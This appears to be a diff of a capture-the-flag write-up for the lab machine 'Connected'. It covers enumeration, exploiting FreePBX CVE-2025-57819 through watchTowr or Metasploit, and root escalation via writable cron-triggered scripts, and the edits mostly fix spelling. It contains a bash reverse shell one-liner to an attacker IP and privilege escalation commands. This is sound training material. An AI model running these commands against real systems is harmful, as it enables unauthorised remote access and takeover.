@@ -6,13 +6,13 @@ tags: [cve-2025-57819,sqli,cronjobs]
 media_subpath: /assets/img/connected/
 image: img.jpg
 ---
-Connected is a CVE focused machine, what I mean by that is it does not get exploited by normal exploitaion techniques like you'd expect in a web app. We start with a CVE and go forward with it to get a RCE then use cronjobs to get higher priv. I haven't tried linpeas in this machine if you want you can do and let me know below.
+Connected is a general machine you'd encounter in real life, it uses an old version of freepbx that leads to it's initial compromise, upon which we see misconfigured cron jobs to get a root shell. It is pretty straight forward. I haven't tried linpeas in this machine if you want you can do and let me know below.
 
 Let's start.
 
 ## Enumeration
 ### nmap
-We start wth a nmap scan as always
+We start with a nmap scan as always
 ```terminal
 └─$ nmap 10.129.67.138   
 
@@ -24,7 +24,7 @@ PORT    STATE SERVICE
 
 Nmap done: 1 IP address (1 host up) scanned in 9.31 seconds
 ```
-so port 22, 80, 443 are open, we'll run a full scan for some additional info
+So port 22, 80, 443 are open, we'll run a full scan for some additional info
 
 ```terminal
 └─$ nmap 10.129.67.138 -p22,80,443 -A
@@ -58,7 +58,7 @@ Aggressive OS guesses: Linux 4.15 - 5.19 (97%), Linux 5.0 - 5.14 (97%), MikroTik
 No exact OS matches for host (test conditions non-ideal).
 Network Distance: 2 hops
 ```
-Now intrestingly we can note the php version, it is vulnerale to php2shell but we won't be looking at that in this lab. You should note the info our scan gave as they come handy during exploits but in this lab it wont be needed so I'll proceed with the writeup.
+Now interestingly we can note the php version, it is vulnerable to php2shell but we won't be looking at that in this lab. You should note the info our scan gave as they come handy during exploits but in this lab it wont be needed so I'll proceed with the write-up.
 
 ### Host Setup
 For accessing our web interfaces (port 80,443) we'll first need to configure our /etc/hosts file to include the ip and domain
@@ -70,22 +70,22 @@ As we visit connected.htb we are given a freepbx admin panel. Now if we pay a cl
 
 ![](freepbx-ver.png){: .shadow w="800"}
 
-## Vulnerabilty Assesment
-Now we see the freepbx version is below 16.0.89 which is vulnerable to unauthenticated SQLi leading to RCE (CVE-2025-57819). Now there are two ways I figured out to exploit this, one is through watchTowr and the other through Metasploit. I'll show both the process here but for the priv escelation process i'll be using the metasploit shell as it is easy to follow for most, but the process for both will be the same as we are spawning the same bash shell.
+## Vulnerability Assessment
+Now we see the freepbx version is below 16.0.89 which is vulnerable to unauthenticated SQLi leading to RCE (CVE-2025-57819). Now there are two ways I figured out to exploit this, one is through watchTowr and the other through Metasploit. I'll show both the process here but for the priv escalation process i'll be using the metasploit shell as it is easy to follow for most, but the process for both will be the same as we are spawning the same bash shell.
 
 ## Initial Foothold
 ### watchTowr
 While I was searching for exploits I came across a post by a Sonny and Piotr explaining the full exploit, how it works and in the end the automation tool - watchTowr. You can read the full documentation [here](https://labs.watchtowr.com/you-already-have-our-personal-data-take-our-phone-calls-too-freepbx-cve-2025-57819/) if you are interested and download watchTowr from [here](https://github.com/watchtowrlabs/watchTowr-vs-FreePBX-CVE-2025-57819?ref=labs.watchtowr.com)
 
-then we use it to get RCE
+Then we use it to get RCE
 
 ![](watchtower.png){: .shadow w="800"}
 
-setup a lister using `nc -nlvp 4444` and send this bash command after url encoding it
+Setup a listener using `nc -nlvp 4444` and send this bash command after url encoding it
 ```terminal
 bash -i >& /dev/tcp/<local-ip>/4444 0>&1
 ```
-and we'll have our first foothold
+And we'll have our first foothold
 
 ![](user-shell.png){: .shadow w="800"}
 
@@ -94,11 +94,11 @@ The process is simple: you search for freepbx -> choose a module (3 in our case)
 
 ![](msf.png){: .shadow w="800"}
 
-fill the required options -> hit run and we get a meterpreter session
+Fill the required options -> hit run and we get a meterpreter session
 
 ![](msf2.png){: .shadow w="800"}
 
-and then we can simply get the user flag
+And then we can simply get the user flag
 
 ![](user-flag.png){: .shadow w="800"}
 
@@ -109,7 +109,8 @@ cat /etc/incron.d/*
 ```
 ![](shell.png){: .shadow w="800"}
 
-now let's see what are the writable files in the /etc directory
+Now let's see what are the writable files in the /etc directory
+
 ```terminal
 find /etc -writable 2>/dev/null | grep -v "/etc/wanpipe\|/etc/asterisk\|/etc/schmooze" 
 ```
@@ -124,7 +125,7 @@ cat /usr/sbin/sysadmin_dahdi_restart
 ```
 ![](dadhi1.png){: .shadow w="800"}
 
-okay so it triggers `/etc/init.d/dadhi`. Let's check that then
+Okay so it triggers `/etc/init.d/dadhi`. Let's check that then
 
 ```terminal
 cat /etc/init.d/dadhi
@@ -139,7 +140,7 @@ echo "restart" > /var/spool/asterisk/sysadmin/dahdi_restart
 ```
 ![](root-shell.png){: .shadow w="800"}
 
-and now we can just cat out out flag
+And now we can just cat out out flag
 
 ![](root-flag.png){: .shadow w="800"}
 
